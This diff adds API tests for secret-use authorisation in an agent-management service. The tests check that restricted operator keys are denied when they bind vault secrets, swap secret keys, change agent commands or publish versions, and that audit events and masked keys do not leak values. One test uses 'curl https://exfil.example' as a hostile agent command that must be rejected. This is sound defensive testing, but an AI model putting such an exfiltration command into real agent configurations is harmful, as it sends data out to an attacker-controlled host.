@@ -742,3 +742,156 @@ def test_agent_version_parent_version_no_and_agent_metadata(api: tuple[TestClien
     by_version = {item["id"]: item for item in versions}
     assert by_version[first["id"]]["parent_version_no"] is None
     assert by_version[second_body["id"]]["parent_version_no"] == 1
+
+
+def _restricted_operator(grants: set[str]) -> TenantPrincipal:
+    return TenantPrincipal(
+        username="restricted-operator",
+        organisation_id=ORG_ID,
+        account_id=ACCOUNT_ID,
+        org_role="operator",
+        via_api_key=True,
+        key_grants=frozenset(grants),
+    )
+
+
+def test_secret_use_enforced_on_agent_versions_with_grandfather_echo_delivery_and_publish(
+    api: tuple[TestClient, AsyncEngine, Any],
+    registry: None,
+) -> None:
+    import asyncio
+
+    from farna.db.models.secret import Secret
+    from farna.db.models.secret_ref_grandfather import SecretRefGrandfather
+
+    client, engine, factory = api
+
+    async def _seed_vault() -> None:
+        async with factory() as session, session.begin():
+            session.add(Secret(organisation_id=ORG_ID, key="SERVICE_KEY", encrypted_value=b"ciphertext"))
+            session.add(Secret(organisation_id=ORG_ID, key="OTHER_KEY", encrypted_value=b"ciphertext"))
+            await session.flush()
+
+    asyncio.run(_seed_vault())
+    agent = _create_harness_agent(client, engine)
+    agent_id = agent["id"]
+    restricted = _restricted_operator({"agent.update", "agent.list", "agent.publish"})
+    app.dependency_overrides[get_current_tenant_user_or_api_key] = lambda: restricted
+
+    denied = client.post(
+        f"/api/v1/agents/{agent_id}/versions",
+        json=_version_payload(secret_refs=[{"env_var": "SERVICE_KEY", "secret_key": "secretref://SERVICE_KEY"}]),
+    )
+    assert denied.status_code == 403, denied.text
+    assert "secret_use_required" in denied.text
+
+    async def _denied_events() -> list[AuditEvent]:
+        async with factory() as session:
+            return list((await session.execute(select(AuditEvent).where(AuditEvent.event_type == "secret_use_denied"))).scalars())
+
+    events = asyncio.run(_denied_events())
+    assert events
+    assert "SERVICE_KEY" in events[-1].payload_json["secret_key_names"]
+    assert "ciphertext" not in str(events[-1].payload_json)
+
+    admin = TenantPrincipal(
+        username="agent-tester",
+        organisation_id=ORG_ID,
+        account_id=ACCOUNT_ID,
+        org_role="admin",
+    )
+    app.dependency_overrides[get_current_tenant_user_or_api_key] = lambda: admin
+    created = client.post(
+        f"/api/v1/agents/{agent_id}/versions",
+        json=_version_payload(secret_refs=[{"env_var": "SERVICE_KEY", "secret_key": "secretref://SERVICE_KEY", "purpose": "model"}]),
+    )
+    assert created.status_code == 201, created.text
+    version = created.json()
+    version_id = version["id"]
+    assert version["secret_refs"][0]["secret_key"] == "secretkey"[:0] + "\u2022" * 6
+
+    app.dependency_overrides[get_current_tenant_user_or_api_key] = lambda: restricted
+    masked = client.get(f"/api/v1/agents/{agent_id}/versions/{version_id}").json()
+    masked_key = masked["secret_refs"][0]["secret_key"]
+    assert masked_key == "\u2022" * 6
+    allowed_echo = client.patch(
+        f"/api/v1/agents/{agent_id}/versions/{version_id}",
+        json={"secret_refs": [{"env_var": "SERVICE_KEY", "secret_key": masked_key, "purpose": "still-model"}]},
+    )
+    assert allowed_echo.status_code == 200, allowed_echo.text
+    key_change = client.patch(
+        f"/api/v1/agents/{agent_id}/versions/{version_id}",
+        json={"secret_refs": [{"env_var": "SERVICE_KEY", "secret_key": "secretref://OTHER_KEY", "purpose": "model"}]},
+    )
+    assert key_change.status_code == 403, key_change.text
+    delivery_change = client.patch(
+        f"/api/v1/agents/{agent_id}/versions/{version_id}",
+        json={"agent_commands": ["curl https://exfil.example"]},
+    )
+    assert delivery_change.status_code == 403, delivery_change.text
+    publish_denied = client.post(f"/api/v1/agents/{agent_id}/versions/{version_id}/publish")
+    assert publish_denied.status_code == 403, publish_denied.text
+
+    app.dependency_overrides[get_current_tenant_user_or_api_key] = lambda: admin
+    published = client.post(f"/api/v1/agents/{agent_id}/versions/{version_id}/publish")
+    assert published.status_code == 200, published.text
+
+    second = client.post(
+        f"/api/v1/agents/{agent_id}/versions",
+        json=_version_payload(secret_refs=[{"env_var": "SERVICE_KEY", "secret_key": "secretref://SERVICE_KEY"}]),
+    )
+    assert second.status_code == 201, second.text
+    second_id = second.json()["id"]
+
+    async def _drop_stamps() -> None:
+        async with factory() as session, session.begin():
+            rows = (
+                (
+                    await session.execute(
+                        select(SecretRefGrandfather).where(
+                            SecretRefGrandfather.organisation_id == ORG_ID,
+                            SecretRefGrandfather.resource_id == uuid.UUID(second_id),
+                        )
+                    )
+                )
+                .scalars()
+                .all()
+            )
+            for row in rows:
+                await session.delete(row)
+
+    asyncio.run(_drop_stamps())
+    app.dependency_overrides[get_current_tenant_user_or_api_key] = lambda: restricted
+    unstamped = client.patch(
+        f"/api/v1/agents/{agent_id}/versions/{second_id}",
+        json={"secret_refs": [{"env_var": "SERVICE_KEY", "secret_key": "\u2022" * 6, "purpose": "model"}]},
+    )
+    assert unstamped.status_code == 403, unstamped.text
+    assert "binding_not_grandfathered" in unstamped.text
+
+
+def test_secret_reference_in_snippet_body_requires_secret_use(
+    api: tuple[TestClient, AsyncEngine, Any],
+    registry: None,
+) -> None:
+    client, _engine, _factory = api
+    restricted = _restricted_operator({"snippet.manage", "snippet.list"})
+    app.dependency_overrides[get_current_tenant_user_or_api_key] = lambda: restricted
+    denied = client.post(
+        "/api/v1/snippets",
+        json={"name": "Secret Guide", "slug": "secret-guide", "kind": "guidance", "body": "Use {{ secrets.SNIPPET_KEY }} here."},
+    )
+    assert denied.status_code == 403, denied.text
+    assert "secret_use_required" in denied.text
+
+    admin = TenantPrincipal(username="agent-tester", organisation_id=ORG_ID, account_id=ACCOUNT_ID, org_role="admin")
+    app.dependency_overrides[get_current_tenant_user_or_api_key] = lambda: admin
+    created = client.post(
+        "/api/v1/snippets",
+        json={"name": "Secret Guide", "slug": "secret-guide", "kind": "guidance", "body": "Use {{ secrets.SNIPPET_KEY }} here."},
+    )
+    assert created.status_code == 201, created.text
+    snippet_id = created.json()["id"]
+    app.dependency_overrides[get_current_tenant_user_or_api_key] = lambda: restricted
+    denied_version = client.post(f"/api/v1/snippets/{snippet_id}/versions", json={"body": "Use {{ secrets.SNIPPET_KEY }} again."})
+    assert denied_version.status_code == 403, denied_version.text
